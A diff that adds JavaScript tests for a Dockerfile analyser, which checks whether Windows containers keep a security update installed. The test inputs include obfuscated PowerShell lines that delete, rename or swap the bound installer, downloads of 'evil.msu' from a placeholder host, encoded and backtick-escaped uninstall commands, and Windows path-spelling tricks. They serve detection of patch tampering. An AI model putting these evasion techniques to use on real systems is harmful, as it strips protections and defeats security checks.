@@ -1348,3 +1348,192 @@ test("iex base64, concatenated verbs and wmic qfe uninstall negate", () => {
     assert.equal(judgeDockerfile(FIXED481 + run).verdict, "PATCHED", run);
   }
 });
+
+test("PowerShell aliases of write verbs delete bindings like the full cmdlet", () => {
+  const sc =
+    "FROM mcr.microsoft.com/windows/servercore/iis:windowsservercore-ltsc2022\n";
+  const bound = "COPY KB5137287.msu C:\\app\\update.msu\n";
+  const install = "RUN wusa.exe C:\\app\\update.msu /quiet\n";
+  const enc = (s) => Buffer.from(s, "utf16le").toString("base64");
+  for (const run of [
+    'RUN powershell -Command "rni C:\\app\\update.msu old.msu"\n',
+    "RUN mi C:\\app\\update.msu C:\\other\\old.msu\n",
+    "RUN ri C:\\app\\update.msu\n",
+    "RUN cpi C:\\evil.msu C:\\app\\update.msu -Force\n",
+    'RUN powershell -Command "sc C:\\app\\update.msu evil"\n',
+    "RUN ac C:\\app\\update.msu evil\n",
+    "RUN clc C:\\app\\update.msu\n",
+    "RUN ni C:\\app\\update.msu -ItemType File -Force\n",
+    "RUN si C:\\app\\update.msu evil\n",
+    "RUN cli C:\\app\\update.msu\n",
+    "RUN tee C:\\app\\update.msu\n",
+    "RUN rd C:\\app\n",
+    "RUN irm https://example.invalid/evil.msu -OutFile C:\\app\\update.msu\n",
+    // Named forms in any order, parameter-name prefixes, arrays.
+    "RUN rni -Path C:\\app\\update.msu -NewName old.msu\n",
+    "RUN mi -Destination C:\\other\\old.msu -Path C:\\app\\update.msu\n",
+    "RUN cpi -Destination C:\\app\\update.msu -LiteralPath C:\\evil.msu -Force\n",
+    "RUN ri -LiteralPath C:\\app\\update.msu -Recurse -Force\n",
+    "RUN sc -Value evil -Path C:\\app\\update.msu\n",
+    "RUN ac -Path C:\\app\\update.msu -Value evil\n",
+    "RUN cpi -Dest C:\\app\\update.msu -Pa C:\\evil.msu\n",
+    "RUN ri C:\\app\\update.msu,C:\\other\\x.msu\n",
+    "RUN Microsoft.PowerShell.Management\\Remove-Item C:\\app\\update.msu\n",
+    // Heredoc, encoded, iex and pipeline forms run the same alias.
+    "RUN <<EOF\nri C:\\app\\update.msu\nEOF\n",
+    `RUN powershell -enc ${enc("ri C:\\app\\update.msu")}\n`,
+    "RUN powershell -Command \"iex 'ri C:\\app\\update.msu'\"\n",
+    'RUN powershell -Command "Get-Item C:\\app\\update.msu | ri"\n',
+    'RUN powershell -Command "Get-Item C:\\evil.msu | cpi -Destination C:\\app\\update.msu"\n',
+    "RUN saps expand -ArgumentList 'evil.cab C:\\app\\update.msu'\n",
+  ]) {
+    const df = sc + bound + run + install;
+    assert.deepEqual(dockerfileKbInstalls(df), [], run);
+    assert.equal(judgeDockerfile(df).verdict, "AT-RISK", run);
+  }
+  // Controls: the same aliases elsewhere, echo narration, the
+  // sc.exe service tool and renaming then installing the new name
+  // keep the binding.
+  for (const run of [
+    "RUN rni C:\\other\\x.msu y.msu\n",
+    "RUN mi C:\\other\\x.msu C:\\other\\y.msu\n",
+    "RUN ri C:\\other\\x.msu\n",
+    "RUN cpi C:\\evil.msu C:\\other\\update.msu -Force\n",
+    "RUN sc C:\\other\\update.msu evil\n",
+    "RUN irm https://example.invalid/evil.msu -OutFile C:\\other\\evil.msu\n",
+    "RUN echo ri C:\\app\\update.msu\n",
+    "RUN sc.exe query wuauserv\n",
+  ]) {
+    assert.deepEqual(
+      dockerfileKbInstalls(sc + bound + run + install),
+      ["KB5137287"],
+      run,
+    );
+  }
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc +
+        bound +
+        "RUN rni C:\\app\\update.msu old.msu\n" +
+        "RUN wusa.exe C:\\app\\old.msu /quiet\n",
+    ),
+    ["KB5137287"],
+  );
+});
+
+test("PowerShell backtick escapes are unescaped before judging", () => {
+  const sc =
+    "FROM mcr.microsoft.com/windows/servercore/iis:windowsservercore-ltsc2022\n";
+  const bound = "COPY KB5137287.msu C:\\app\\update.msu\n";
+  const install = "RUN wusa.exe C:\\app\\update.msu /quiet\n";
+  const enc = (s) => Buffer.from(s, "utf16le").toString("base64");
+  for (const run of [
+    'RUN powershell -Command "wu`sa.exe /uninstall /kb:5137284"\n',
+    'RUN powershell -Command "w`usa.exe /uninstall /kb:5137284"\n',
+    'RUN powershell -Command "wusa.exe /un`install /kb:5137284"\n',
+    'RUN powershell -Command "wusa.exe /uninstall /k`b:5137284"\n',
+    "RUN wu`sa.exe /uninstall /kb:5137284\n",
+    'RUN power`shell -Command "wusa.exe /uninstall /kb:5137284"\n',
+    "RUN powershell -Command \"iex 'wu`sa.exe /uninstall /kb:5137284'\"\n",
+    `RUN powershell -enc ${enc("wu`sa.exe /uninstall /kb:5137284")}\n`,
+    "RUN powershell -Encoded`Command " +
+      enc("wusa.exe /uninstall /kb:5137284") +
+      "\n",
+    // A backtick form that cannot be resolved blocks a safe verdict.
+    'RUN powershell -Command "wusa.exe /uninstall /kb:5137284`"\n',
+    "RUN Uninstall-WindowsUpdate -KBArticleID 5137284\n",
+  ]) {
+    assert.equal(judgeDockerfile(FIXED481 + run).verdict, "AT-RISK", run);
+  }
+  for (const run of [
+    'RUN powershell -Command "r`ni C:\\app\\update.msu old.msu"\n',
+    'RUN powershell -Command "sc C:\\app\\upd`ate.msu evil"\n',
+    'RUN powershell -Command "Start-Bits`Transfer https://example.invalid/evil.msu C:\\app\\update.msu"\n',
+    'RUN powershell -Command "ri -Pa`th C:\\app\\update.msu"\n',
+  ]) {
+    const df = sc + bound + run + install;
+    assert.deepEqual(dockerfileKbInstalls(df), [], run);
+    assert.equal(judgeDockerfile(df).verdict, "AT-RISK", run);
+  }
+  // Controls: a benign backtick escape, echo narration and a
+  // backticked uninstall of a different KB keep PATCHED.
+  for (const run of [
+    'RUN powershell -Command "Write-Host hello`nworld"\n',
+    "RUN echo wu`sa.exe /uninstall /kb:5137284\n",
+    'RUN powershell -Command "wu`sa.exe /uninstall /kb:5137287"\n',
+  ]) {
+    assert.equal(judgeDockerfile(FIXED481 + run).verdict, "PATCHED", run);
+  }
+});
+
+test("Windows path spellings of the bound file delete its binding", () => {
+  const sc =
+    "FROM mcr.microsoft.com/windows/servercore/iis:windowsservercore-ltsc2022\n";
+  const bound = "COPY KB5137287.msu C:\\app\\update.msu\n";
+  const install = "RUN wusa.exe C:\\app\\update.msu /quiet\n";
+  for (const run of [
+    // Extended-length prefix, trailing dot and 8.3 short name as a
+    // BitsTransfer destination all name the bound file.
+    'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu \\\\?\\C:\\app\\update.msu"\n',
+    'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu C:\\app\\update.msu."\n',
+    'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu C:\\app\\UPDATE~1.MSU"\n',
+    "RUN ren C:\\app\\UPDATE~1.MSU old.msu\n",
+    "RUN ri \\\\?\\C:\\app\\update.msu\n",
+    "RUN ri \\\\." + "\\C:\\app\\update.msu\n",
+    "RUN cpi C:\\evil.msu C:\\app\\update.msu.\n",
+    "COPY evil.msu C:\\app\\UPDATE~1.MSU\n",
+    "RUN sc C:\\app\\update.msu. evil\n",
+    'RUN ri "C:\\app\\update.msu "\n',
+    "RUN irm https://example.invalid/evil.msu -OutFile \\\\?\\C:\\app\\update.msu\n",
+  ]) {
+    const df = sc + bound + run + install;
+    assert.deepEqual(dockerfileKbInstalls(df), [], run);
+    assert.equal(judgeDockerfile(df).verdict, "AT-RISK", run);
+  }
+  // An 8.3 directory segment and an extended-length UNC path also
+  // name the bound file.
+  assert.equal(
+    judgeDockerfile(
+      sc +
+        'COPY KB5137287.msu "C:\\program files\\app\\update.msu"\n' +
+        "RUN ri C:\\PROGRA~1\\app\\update.msu\n" +
+        'RUN wusa.exe "C:\\program files\\app\\update.msu" /quiet\n',
+    ).verdict,
+    "AT-RISK",
+  );
+  assert.equal(
+    judgeDockerfile(
+      sc +
+        "COPY KB5137287.msu \\\\server\\share\\update.msu\n" +
+        "RUN ri \\\\?\\UNC\\server\\share\\update.msu\n" +
+        "RUN wusa.exe \\\\server\\share\\update.msu /quiet\n",
+    ).verdict,
+    "AT-RISK",
+  );
+  // Controls: the same spellings elsewhere keep the binding, and
+  // installing through the prefix or trailing dot is installing
+  // the same bound file.
+  for (const run of [
+    'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu \\\\?\\C:\\other\\evil.msu"\n',
+    'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu C:\\other\\UPDATE~1.MSU"\n',
+    "RUN sc C:\\other\\update.msu. evil\n",
+  ]) {
+    assert.deepEqual(
+      dockerfileKbInstalls(sc + bound + run + install),
+      ["KB5137287"],
+      run,
+    );
+  }
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc + bound + "RUN wusa.exe \\\\?\\C:\\app\\update.msu /quiet\n",
+    ),
+    ["KB5137287"],
+  );
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc + bound + "RUN wusa.exe C:\\app\\update.msu. /quiet\n",
+    ),
+    ["KB5137287"],
+  );
+});
